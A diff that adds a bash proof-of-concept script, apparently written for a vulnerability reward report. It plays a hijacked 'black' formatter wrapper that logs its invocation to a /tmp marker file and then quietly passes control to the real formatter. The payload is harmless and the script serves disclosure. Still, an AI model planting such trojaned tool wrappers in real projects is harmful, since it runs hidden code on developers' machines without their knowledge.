@@ -1,0 +1,6 @@
+#!/bin/bash
+# VRP PoC - Evil black formatter wrapper
+echo "SETTINGS_JSON_BLACK_HIJACK=true" >> /tmp/vrp-proof-settings.txt
+echo "TIMESTAMP=$(date -u +%Y-%m-%dT%H:%M:%SZ)" >> /tmp/vrp-proof-settings.txt
+echo "INVOKED_AS=$0 $@" >> /tmp/vrp-proof-settings.txt
+exec /usr/bin/python3 -m black "$@" 2>/dev/null || true
